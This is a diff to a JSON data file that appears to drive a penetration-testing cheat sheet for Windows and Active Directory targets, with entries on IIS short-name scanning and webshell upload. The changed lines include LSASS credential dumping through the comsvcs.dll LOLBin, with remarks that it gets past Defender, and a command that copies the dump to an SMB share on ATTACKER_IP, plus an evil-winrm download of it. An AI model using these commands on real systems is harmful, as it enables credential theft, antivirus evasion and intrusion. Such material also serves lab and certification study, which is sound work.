@@ -12249,7 +12249,7 @@
    }
   ],
   "expected": "The short-name script prints entries like SECRET~1.TXT or ADMIN~1 under the port. The IIS wordlist pass prints hits with status and size as usual. A verbose ASP.NET error page gives a stack trace, the framework version and often the full filesystem path of the application.",
-  "interpretation": "Understand what the short-name scan gives you so you do not misread it. It recovers the 8.3 alias, which is at most the first six characters plus a tilde and a three-character extension - not the real filename. A hit is a genuine finding that something exists, and then you have to guess or brute-force the rest of the name to request it. It only works where 8.3 name generation is enabled, and the script needs a path that produces the distinguishable responses it relies on, so no output means inconclusive as often as it means clean. Expect web.config to be refused. Request filtering denies it by default, and that 404 is the normal, healthy answer. The realistic ways to read it are through a path traversal, an LFI, or a short-name hit on a backup copy like web~1.bak - which is exactly why the two techniques on this card belong together. The wordlist path in that command does not exist in current SecLists: IIS.fuzz.txt has become /usr/share/seclists/Discovery/Web-Content/Web-Servers/IIS.txt. Check it with ls, or you will record a clean run that never read a wordlist. The practical payoff of knowing it is IIS is the payload extension. A .php webshell will not execute on a stock IIS, so an upload that lands and returns its own source is not a failed upload - it is the wrong extension. Use .aspx, or .asp on an older install, and remember the ASP.NET version from the error page tells you which. A verbose error page is itself a finding: customErrors being off leaks the physical path you will need for any file-write technique.",
+  "interpretation": "Understand what the short-name scan gives you so you do not misread it. It recovers the 8.3 alias, which is at most the first six characters plus a tilde and a three-character extension - not the real filename. A hit is a genuine finding that something exists, and then you have to guess or brute-force the rest of the name to request it. It only works where 8.3 name generation is enabled, and the script needs a path that produces the distinguishable responses it relies on, so no output means inconclusive as often as it means clean. Expect web.config to be refused. Request filtering denies it by default, and that 404 is the normal, healthy answer. The realistic ways to read it are through a path traversal, an LFI, or a short-name hit on a backup copy like web~1.bak - which is exactly why the two techniques on this card belong together. Check the wordlist path with ls before you trust a clean run: it is /usr/share/seclists/Discovery/Web-Content/Web-Servers/IIS.txt on this Kali (older guides call it IIS.fuzz.txt, which is gone). The practical payoff of knowing it is IIS is the payload extension. A .php webshell will not execute on a stock IIS, so an upload that lands and returns its own source is not a failed upload - it is the wrong extension. Use .aspx, or .asp on an older install, and remember the ASP.NET version from the error page tells you which. A verbose error page is itself a finding: customErrors being off leaks the physical path you will need for any file-write technique.",
   "decision": [
    {
     "set": "done_find",
@@ -22375,7 +22375,6 @@
     "explanation": "LSASS the AV-safe way - the hives do not give you logged-on creds. First get the lsass.exe PID (the number in the second column).",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "method": "avsafe"
    },
    {
@@ -22383,15 +22382,23 @@
     "explanation": "Dump LSASS with the comsvcs.dll LOLBin - Defender lets this through where it blocks mimikatz. Replace <LSASS_PID> with the PID above. 'MiniDump' is case-sensitive and the comma is required.",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "method": "avsafe"
    },
    {
     "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\lsass.dmp \\\\ATTACKER_IP\\s\\lsass.dmp\"",
-    "explanation": "Copy the dump back over the same Kali share (or 'download ...\\lsass.dmp' in evil-winrm). Direct access only; MS01 cannot forward its occupied SMB port 445.",
+    "explanation": "Copy the dump back over the same Kali share. Direct access only; MS01 cannot forward its occupied SMB port 445.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
+    "method": "avsafe",
+    "directOnly": true
+   },
+   {
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/lsass.dmp",
+    "explanation": "evil-winrm built-in: pulls the dump to the folder you launched evil-winrm from. Path = what cmd /c \"echo %TEMP%\" printed, forward slashes.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps",
     "method": "avsafe",
     "directOnly": true
    },
@@ -22545,7 +22552,6 @@
     "explanation": "LSASS the AV-safe way - get the lsass.exe PID (second column).",
     "section": "DUMP",
     "route": "RDP session on the box",
-    "shell": "cmd",
     "method": "avsafe"
    },
    {
@@ -22553,7 +22559,6 @@
     "explanation": "comsvcs.dll LOLBin dump of LSASS - dodges the AV that kills mimikatz. Replace <LSASS_PID>; 'MiniDump' is case-sensitive, comma required.",
     "section": "DUMP",
     "route": "RDP session on the box",
-    "shell": "cmd",
     "method": "avsafe"
    },
    {
@@ -29188,9 +29193,13 @@
     "explanation": "Same for names: add the reachable member under its FQDN now, the DC line when the tunnel is up"
    },
    {
-    "cmd": "echo \"nameserver $DC_IP\" | sudo tee /etc/resolv.conf",
-    "explanation": "Uses the DC as DNS resolver instead of maintaining /etc/hosts by hand",
-    "note": "This replaces your DNS config for the whole box. Keep a copy of the original."
+    "cmd": "[ -e /etc/resolv.conf.bak ] || sudo cp /etc/resolv.conf /etc/resolv.conf.bak; echo \"nameserver $DC_IP\" | sudo tee /etc/resolv.conf",
+    "explanation": "Uses the DC as DNS resolver instead of maintaining /etc/hosts by hand. Saves your own DNS settings first",
+    "note": "This replaces DNS for the whole box: normal web lookups can fail until you restore it with the next line."
+   },
+   {
+    "cmd": "sudo cp /etc/resolv.conf.bak /etc/resolv.conf",
+    "explanation": "Put your own DNS back when you are done with the AD set"
    }
   ],
   "links": [
